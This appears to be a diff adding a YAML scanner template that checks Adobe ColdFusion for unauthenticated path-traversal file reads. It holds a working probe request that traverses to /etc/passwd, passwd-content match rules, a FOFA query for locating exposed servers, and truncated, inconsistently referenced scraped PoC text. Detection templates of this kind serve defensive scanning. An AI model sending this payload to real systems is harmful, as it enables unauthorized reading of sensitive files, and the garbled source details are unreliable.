@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-6884'
+Name: 'A2-1AdobeColdFusion-任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/CFIDE/adminapi/_servermanager/servermanager.cfc?method=getHeartBeat'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+      Accept: '*/*'
+    Remark: '第一步：getHeartBeat 探活并获取 uuid（语料原版"获取uuid"步骤）'
+  - Method: GET
+    Url: '/pms?module=logging&file_name=../../../../../../../etc/passwd&number_of_lines=100'
+    Headers: |-
+      User-Agent: Mozilla/2.0 (compatible; MSIE 8.0; Windows NT 6.1)
+      Accept: '*/*'
+    Remark: '第二步：logging 模块路径穿越读取 /etc/passwd，响应体出现 passwd 内容特征即判定'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】A2-1AdobeColdFusion-任意文件读取
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EA2-1AdobeColdFusion-任意文件读取%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E由于 Adobe ColdFusion 的访问控制不当，未经身份认证的远程攻击者可以构造恶意请求读取目标服务器上的任意文件，泄露敏感信息。%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3EColdFusion 2023 <= Update 6%3Cbr%3E
+  ColdFusion 2021 <= Update 12%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970453422256.webp" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Eapp="Adobe-ColdFusion" && title=="Error Occurred While Processing Request"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E获取uuid%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /CFIDE/adminapi/_servermanager/servermanager.cfc?method=getHeartBeat HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970453173323.png" alt="image"%3E%3Cbr%3E
+  payload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /pms?module=logging&file_name=../../../../../../../etc/passwd&number_of_lines=100 HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/2.0 (c
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-16712）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116712
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970453173323.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970454128173.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: A2-1AdobeColdFusion-任意文件读取
+    Description: |
+      【语料描述】A2-1AdobeColdFusion-任意文件读取
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EA2-1AdobeColdFusion-任意文件读取%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E由于 Adobe ColdFusion 的访问控制不当，未经身份认证的远程攻击者可以构造恶意请求读取目标服务器上的任意文件，泄露敏感信息。%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3EColdFusion 2023 <= Update 6%3Cbr%3E
+      ColdFusion 2021 <= Update 12%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970453422256.webp" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Eapp="Adobe-ColdFusion" && title=="Error Occurred While Processing Request"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E获取uuid%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /CFIDE/adminapi/_servermanager/servermanager.cfc?method=getHeartBeat HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970453173323.png" alt="image"%3E%3Cbr%3E
+      payload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /pms?module=logging&file_name=../../../../../../../etc/passwd&number_of_lines=100 HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/2.0 (c
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-16712）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-16712)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-16712). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
